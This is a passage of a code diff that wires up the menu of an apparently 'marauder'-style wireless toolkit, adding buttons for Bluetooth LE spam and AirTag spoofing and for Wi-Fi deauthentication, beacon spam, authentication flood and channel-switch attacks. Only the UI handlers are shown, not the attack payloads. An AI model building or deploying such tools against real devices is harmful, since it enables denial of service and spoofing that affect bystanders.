 void back_button_event(lv_event_t *event) {
     LV_UNUSED(event);
+
+    if (app.wifi_scan_state == WiFiScanState::running) {
+        stop_wifi_scan();
+        return;
+    }
+
     if (app.ble_scan_state == BleScanState::running) {
-        stop_ble_scan();
+        if (is_ble_attack(app.ble_mode)) {
+            stop_ble_attack();
+        } else {
+            stop_ble_scan();
+        }
+        return;
+    }
+
+    if (app.view == AppView::wifi_attacks) {
+        show_wifi_menu();
+        return;
+    }
+
+    if (app.view == AppView::wifi_menu || app.view == AppView::wifi_results) {
+        show_main_menu();
+        return;
+    }
+
+    if (app.view == AppView::bluetooth_attacks) {
+        show_bluetooth_menu();
         return;
     }
 
@@ -443,7 +1087,7 @@ void back_button_event(lv_event_t *event) {
 
 void wifi_button_event(lv_event_t *event) {
     LV_UNUSED(event);
-    start_wifi_scan();
+    show_wifi_menu();
 }
 
 void bluetooth_button_event(lv_event_t *event) {
@@ -471,6 +1115,108 @@ void bt_meta_button_event(lv_event_t *event) {
     start_ble_scan(BleScanMode::meta);
 }
 
+void bt_skimmer_button_event(lv_event_t *event) {
+    LV_UNUSED(event);
+    start_ble_scan(BleScanMode::skimmer);
+}
+
+void bt_attacks_button_event(lv_event_t *event) {
+    LV_UNUSED(event);
+    show_bluetooth_attacks();
+}
+
+void bt_sour_apple_button_event(lv_event_t *event) {
+    LV_UNUSED(event);
+    start_ble_attack(BleScanMode::sour_apple);
+}
+
+void bt_apple_juice_button_event(lv_event_t *event) {
+    LV_UNUSED(event);
+    start_ble_attack(BleScanMode::apple_juice);
+}
+
+void bt_swiftpair_button_event(lv_event_t *event) {
+    LV_UNUSED(event);
+    start_ble_attack(BleScanMode::swiftpair);
+}
+
+void bt_samsung_button_event(lv_event_t *event) {
+    LV_UNUSED(event);
+    start_ble_attack(BleScanMode::samsung);
+}
+
+void bt_google_button_event(lv_event_t *event) {
+    LV_UNUSED(event);
+    start_ble_attack(BleScanMode::google);
+}
+
+void bt_flipper_spam_button_event(lv_event_t *event) {
+    LV_UNUSED(event);
+    start_ble_attack(BleScanMode::flipper_spam);
+}
+
+void bt_spam_all_button_event(lv_event_t *event) {
+    LV_UNUSED(event);
+    start_ble_attack(BleScanMode::spam_all);
+}
+
+void bt_airtag_spoof_button_event(lv_event_t *event) {
+    LV_UNUSED(event);
+    start_ble_attack(BleScanMode::airtag_spoof);
+}
+
+// WiFi scan buttons
+void wifi_ap_scan_button_event(lv_event_t *event) {
+    LV_UNUSED(event);
+    start_wifi_mode(WiFiMode::ap_scan);
+}
+
+void wifi_station_button_event(lv_event_t *event) {
+    LV_UNUSED(event);
+    start_wifi_mode(WiFiMode::station);
+}
+
+void wifi_probe_button_event(lv_event_t *event) {
+    LV_UNUSED(event);
+    start_wifi_mode(WiFiMode::probe_sniff);
+}
+
+void wifi_deauth_sniff_button_event(lv_event_t *event) {
+    LV_UNUSED(event);
+    start_wifi_mode(WiFiMode::deauth_sniff);
+}
+
+void wifi_chan_analyzer_button_event(lv_event_t *event) {
+    LV_UNUSED(event);
+    start_wifi_mode(WiFiMode::chan_analyzer);
+}
+
+void wifi_scans_attacks_button_event(lv_event_t *event) {
+    LV_UNUSED(event);
+    show_wifi_attacks();
+}
+
+// WiFi attack buttons
+void wifi_beacon_spam_button_event(lv_event_t *event) {
+    LV_UNUSED(event);
+    start_wifi_mode(WiFiMode::beacon_spam);
+}
+
+void wifi_deauth_attack_button_event(lv_event_t *event) {
+    LV_UNUSED(event);
+    start_wifi_mode(WiFiMode::deauth_attack);
+}
+
+void wifi_auth_flood_button_event(lv_event_t *event) {
+    LV_UNUSED(event);
+    start_wifi_mode(WiFiMode::auth_flood);
+}
+
+void wifi_csa_button_event(lv_event_t *event) {
+    LV_UNUSED(event);
+    start_wifi_mode(WiFiMode::csa_attack);
+}
+
 void ensure_initialized() {
     if (app.initialized) {
         return;
@@ -484,6 +1230,27 @@ void ensure_initialized() {
     lv_obj_add_event_cb(app.ui.bt_airtag_button, bt_airtag_button_event, LV_EVENT_CLICKED, nullptr);
     lv_obj_add_event_cb(app.ui.bt_flipper_button, bt_flipper_button_event, LV_EVENT_CLICKED, nullptr);
     lv_obj_add_event_cb(app.ui.bt_meta_button, bt_meta_button_event, LV_EVENT_CLICKED, nullptr);
+    lv_obj_add_event_cb(app.ui.bt_skimmer_button, bt_skimmer_button_event, LV_EVENT_CLICKED, nullptr);
+    lv_obj_add_event_cb(app.ui.bt_attacks_button, bt_attacks_button_event, LV_EVENT_CLICKED, nullptr);
+    lv_obj_add_event_cb(app.ui.bt_sour_apple_button, bt_sour_apple_button_event, LV_EVENT_CLICKED, nullptr);
+    lv_obj_add_event_cb(app.ui.bt_apple_juice_button, bt_apple_juice_button_event, LV_EVENT_CLICKED, nullptr);
+    lv_obj_add_event_cb(app.ui.bt_swiftpair_button, bt_swiftpair_button_event, LV_EVENT_CLICKED, nullptr);
+    lv_obj_add_event_cb(app.ui.bt_samsung_button, bt_samsung_button_event, LV_EVENT_CLICKED, nullptr);
+    lv_obj_add_event_cb(app.ui.bt_google_button, bt_google_button_event, LV_EVENT_CLICKED, nullptr);
+    lv_obj_add_event_cb(app.ui.bt_flipper_spam_button, bt_flipper_spam_button_event, LV_EVENT_CLICKED, nullptr);
+    lv_obj_add_event_cb(app.ui.bt_spam_all_button, bt_spam_all_button_event, LV_EVENT_CLICKED, nullptr);
+    lv_obj_add_event_cb(app.ui.bt_airtag_spoof_button, bt_airtag_spoof_button_event, LV_EVENT_CLICKED, nullptr);
+    // WiFi buttons
+    lv_obj_add_event_cb(app.ui.wifi_ap_scan_button,       wifi_ap_scan_button_event,       LV_EVENT_CLICKED, nullptr);
+    lv_obj_add_event_cb(app.ui.wifi_station_button,       wifi_station_button_event,       LV_EVENT_CLICKED, nullptr);
+    lv_obj_add_event_cb(app.ui.wifi_probe_button,         wifi_probe_button_event,         LV_EVENT_CLICKED, nullptr);
+    lv_obj_add_event_cb(app.ui.wifi_deauth_sniff_button,  wifi_deauth_sniff_button_event,  LV_EVENT_CLICKED, nullptr);
+    lv_obj_add_event_cb(app.ui.wifi_chan_analyzer_button,  wifi_chan_analyzer_button_event,  LV_EVENT_CLICKED, nullptr);
+    lv_obj_add_event_cb(app.ui.wifi_scans_attacks_button, wifi_scans_attacks_button_event, LV_EVENT_CLICKED, nullptr);
+    lv_obj_add_event_cb(app.ui.wifi_beacon_spam_button,   wifi_beacon_spam_button_event,   LV_EVENT_CLICKED, nullptr);
+    lv_obj_add_event_cb(app.ui.wifi_deauth_attack_button, wifi_deauth_attack_button_event, LV_EVENT_CLICKED, nullptr);
+    lv_obj_add_event_cb(app.ui.wifi_auth_flood_button,    wifi_auth_flood_button_event,    LV_EVENT_CLICKED, nullptr);
+    lv_obj_add_event_cb(app.ui.wifi_csa_button,           wifi_csa_button_event,           LV_EVENT_CLICKED, nullptr);
     app.initialized = true;
     show_main_menu();
 }
@@ -522,7 +1289,11 @@ extern "C" void marauder_app_tick() {
     }
 
     if (app.ble_scan_state == BleScanState::running) {
-        finish_ble_scan();
+        if (is_ble_attack(app.ble_mode)) {
+            finish_ble_attack();
+        } else {
+            finish_ble_scan();
+        }
     }
 }
 
